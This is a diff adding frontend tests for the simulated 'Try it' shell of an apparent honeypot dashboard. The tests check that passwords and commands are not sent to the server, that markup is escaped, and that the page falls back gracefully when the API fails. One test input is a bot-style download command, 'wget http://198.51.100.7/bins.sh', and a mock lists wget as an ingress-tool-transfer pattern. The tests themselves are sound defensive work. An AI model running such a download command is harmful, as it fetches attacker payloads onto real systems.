@@ -240,6 +240,160 @@ describe("App", () => {
     expect(screen.getByRole("tab", { name: "Live activity" })).toHaveFocus();
   });
 
+  describe("on the Try it page", () => {
+    // sha256("123456") = 8d969eef…
+    const SUFFIX = "69eef6ecad3c29a3a629280e686cf0c3f5d5a86aff3ca12020c923adc6c92";
+
+    beforeEach(() => {
+      window.scrollBy = vi.fn();
+      window.scrollTo = vi.fn();
+      window.history.replaceState(null, "", "/?view=try");
+      const json = (body) => Promise.resolve({ ok: true, json: () => Promise.resolve(body) });
+      global.fetch = vi.fn((url) => {
+        const u = String(url);
+        requested.push(u);
+        if (u.includes("/passwords/range/")) return json({ results: [{ suffix: SUFFIX, pairs: 12, attempts: 14469, usernames: ["root"] }] });
+        if (u.includes("/commands/lookup")) return json({ exact: { total: 12289, unique_ips: 1867 }, template: null, program: null });
+        if (u.includes("/mitre")) return json([{ id: "T1105", name: "Ingress Tool Transfer (T1105)", description: "d", patterns: [{ source: "wget", flags: "i" }] }]);
+        if (u.includes("/commands")) return json({ rows: [{ command: "whoami", total: "12289", unique_ips: "1867", tags: [] }], total: 1, counts: {}, allTotal: 1 });
+        return json(payloadFor(u));
+      });
+    });
+
+    const logIn = async (password) => {
+      fireEvent.change(await screen.findByLabelText("Password"), { target: { value: password } });
+      fireEvent.click(screen.getByRole("button", { name: "Log in" }));
+    };
+    const type = (line) => {
+      fireEvent.change(screen.getByLabelText(/at the prompt/), { target: { value: line } });
+      fireEvent.click(screen.getByRole("button", { name: "Run" }));
+    };
+
+    it("is one click from the overview", async () => {
+      window.history.replaceState(null, "", "/");
+      render(<App />);
+      fireEvent.click(await screen.findByRole("button", { name: "Try it yourself" }));
+      expect(window.location.search).toBe("?view=try");
+      expect(await screen.findByRole("heading", { level: 2, name: "Log in" })).toBeInTheDocument();
+    });
+
+    it("says it is a simulation before asking for anything", async () => {
+      render(<App />);
+      expect(await screen.findByText(/simulation inside this page/i)).toBeInTheDocument();
+      expect(screen.getByText(/commands themselves are not sent/i)).toBeInTheDocument();
+    });
+
+    it("turns away a password no bot has tried, and lets in one they have", async () => {
+      render(<App />);
+      await logIn("a rare one");
+      expect(await screen.findByText("Permission denied.")).toBeInTheDocument();
+      expect(screen.queryByRole("log")).toBeNull();
+
+      await logIn("123456");
+      const log = await screen.findByRole("log");
+      expect(log).toHaveTextContent("Bots have tried that password 14,469 times, with 12 usernames.");
+    });
+
+    it("sends neither the password, the username nor a command", async () => {
+      render(<App />);
+      fireEvent.change(await screen.findByLabelText("Username"), { target: { value: "myname" } });
+      await logIn("123456");
+      await screen.findByRole("log");
+      type("cat my-secret-file");
+      await screen.findByText(/Bots have run exactly this/);
+
+      const sent = requested.join("\n");
+      expect(sent).toMatch(/passwords\/range\/8d9$/m);
+      expect(sent).not.toMatch(/123456|myname|my-secret|69eef6ec/);
+      expect(sent).toMatch(/commands\/lookup\?sha256=[0-9a-f]{64}&program=cat$/m);
+    });
+
+    it("answers a command, says what it does and how common it is", async () => {
+      render(<App />);
+      await logIn("123456");
+      const log = await screen.findByRole("log");
+      fireEvent.click(screen.getByRole("button", { name: /^whoami/ }));
+      expect(log).toHaveTextContent("Asks which account it is logged in as.");
+      expect(await within(log).findByText("Bots have run exactly this 12,289 times, from 1,867 addresses.")).toBeInTheDocument();
+      // Done, so no longer suggested.
+      expect(screen.queryByRole("button", { name: /^whoami/ })).toBeNull();
+    });
+
+    it("recalls earlier commands with the arrow keys", async () => {
+      render(<App />);
+      await logIn("123456");
+      await screen.findByRole("log");
+      type("id");
+      type("pwd");
+      const input = screen.getByLabelText(/at the prompt/);
+      fireEvent.keyDown(input, { key: "ArrowUp" });
+      expect(input).toHaveValue("pwd");
+      fireEvent.keyDown(input, { key: "ArrowUp" });
+      fireEvent.keyDown(input, { key: "ArrowUp" });
+      expect(input).toHaveValue("id");
+      fireEvent.keyDown(input, { key: "ArrowDown" });
+      fireEvent.keyDown(input, { key: "ArrowDown" });
+      expect(input).toHaveValue("");
+    });
+
+    it("keeps the focus on the prompt where there is a keyboard", async () => {
+      const realMatchMedia = window.matchMedia;
+      window.matchMedia = (query) => ({ ...realMatchMedia(query), matches: query.includes("pointer: fine") });
+      try {
+        render(<App />);
+        await logIn("123456");
+        await screen.findByRole("log");
+        expect(screen.getByLabelText(/at the prompt/)).toHaveFocus();
+        const suggestion = screen.getByRole("button", { name: /^whoami/ });
+        suggestion.focus();
+        fireEvent.click(suggestion);
+        expect(screen.getByLabelText(/at the prompt/)).toHaveFocus();
+      } finally {
+        window.matchMedia = realMatchMedia;
+      }
+    });
+
+    it("shows markup a visitor types as text", async () => {
+      render(<App />);
+      await logIn("123456");
+      const log = await screen.findByRole("log");
+      type("echo '<img src=x>'");
+      expect(within(log).getByText("<img src=x>")).toBeInTheDocument();
+      expect(log.querySelector("img")).toBeNull();
+    });
+
+    it("ends in a recap that leads to a real session", async () => {
+      render(<App />);
+      await logIn("123456");
+      await screen.findByRole("log");
+      type("whoami");
+      type("wget http://198.51.100.7/bins.sh");
+      await waitFor(() => expect(screen.getAllByText(/Bots have run exactly this/)).toHaveLength(2));
+      type("exit");
+
+      expect(await screen.findByRole("heading", { level: 2, name: "What you did" })).toBeInTheDocument();
+      expect(screen.getByText(/ran 2 different commands\. All of them have also been run by bots here/)).toBeInTheDocument();
+      expect(screen.getByTitle(/^Ingress Tool Transfer/)).toBeInTheDocument();
+      fireEvent.click(await screen.findByRole("button", { name: /open the recorded session/i }));
+      expect(window.location.search).toContain("session=abc123");
+
+      fireEvent.click(screen.getByRole("button", { name: /start again/i }));
+      expect(await screen.findByRole("heading", { level: 2, name: "Log in" })).toBeInTheDocument();
+    });
+
+    it("still works when the API does not", async () => {
+      global.fetch = vi.fn(() => Promise.resolve({ ok: false, status: 500 }));
+      vi.spyOn(console, "error").mockImplementation(() => {});
+      render(<App />);
+      await logIn("anything");
+      const log = await screen.findByRole("log");
+      expect(log).toHaveTextContent(/could not be looked up/);
+      type("uname");
+      expect(within(log).getByText("Linux")).toBeInTheDocument();
+      expect(await within(log).findByText(/Could not look up/)).toBeInTheDocument();
+    });
+  });
+
   it("flags the sensor as stale when no event has arrived for a while", async () => {
     // The fixture's newest event is months old.
     render(<App />);
